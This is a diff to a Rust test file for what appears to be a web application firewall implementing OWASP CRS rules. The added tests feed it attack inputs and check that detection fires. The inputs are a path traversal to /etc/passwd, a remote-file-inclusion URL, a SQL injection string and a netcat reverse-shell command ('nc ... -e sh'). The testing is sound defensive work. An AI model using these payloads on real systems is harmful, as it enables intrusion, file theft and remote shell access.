@@ -176,11 +176,24 @@ fn lfi_930100_path_traversal() {
         &set,
         1,
         &RequestFields {
-            path_raw: Some(b"/get/%2e%2e%2f%2e%2e%2fetc/passwd"),
+            uri_raw: Some(b"/get/%2e%2e%2f%2e%2e%2fetc/passwd?x=1"),
             ..RequestFields::default()
         },
     );
     assert!(ids(&f).contains(&"930100".to_owned()), "{:?}", ids(&f));
+    let f = eval(
+        &set,
+        1,
+        &RequestFields {
+            path_raw: Some(b"/get/%2e%2e%2f%2e%2e%2fetc/passwd"),
+            ..RequestFields::default()
+        },
+    );
+    assert!(
+        !ids(&f).contains(&"930100".to_owned()),
+        "REQUEST_URI_RAW maps to uri.raw, not path.raw: {:?}",
+        ids(&f)
+    );
     let h = [Pair::new(
         b"referer",
         b"https://example.com/../../etc/passwd",
@@ -360,4 +373,45 @@ fn benign_request_is_clean_at_pl1() {
         },
     );
     assert!(f.is_empty(), "{:?}", ids(&f));
+}
+
+#[test]
+fn raw_query_931110_best_fit_942100_and_escape_sequences_932210() {
+    let set = compiled();
+    let raw = RequestFields {
+        query_raw: Some(b"_CONF[path]=https://example.com/x"),
+        ..RequestFields::default()
+    };
+    assert!(ids(&eval(&set, 1, &raw)).contains(&"931110".to_owned()));
+    let decoded = [Pair::new(b"_CONF[path]", b"https://example.com/x")];
+    let split = RequestFields {
+        query: &decoded,
+        ..RequestFields::default()
+    };
+    assert!(!ids(&eval(&set, 1, &split)).contains(&"931110".to_owned()));
+
+    let q = [Pair::new(b"id", b"%u2019 OR 1=1-- -")];
+    let f = eval(
+        &set,
+        1,
+        &RequestFields {
+            query: &q,
+            ..RequestFields::default()
+        },
+    );
+    assert!(ids(&f).contains(&"942100".to_owned()), "{:?}", ids(&f));
+
+    let q = [Pair::new(
+        b"foo",
+        b";\\n.shell nc 198.51.100.1 6666 -e sh\\n",
+    )];
+    let f = eval(
+        &set,
+        2,
+        &RequestFields {
+            query: &q,
+            ..RequestFields::default()
+        },
+    );
+    assert!(ids(&f).contains(&"932210".to_owned()), "{:?}", ids(&f));
 }
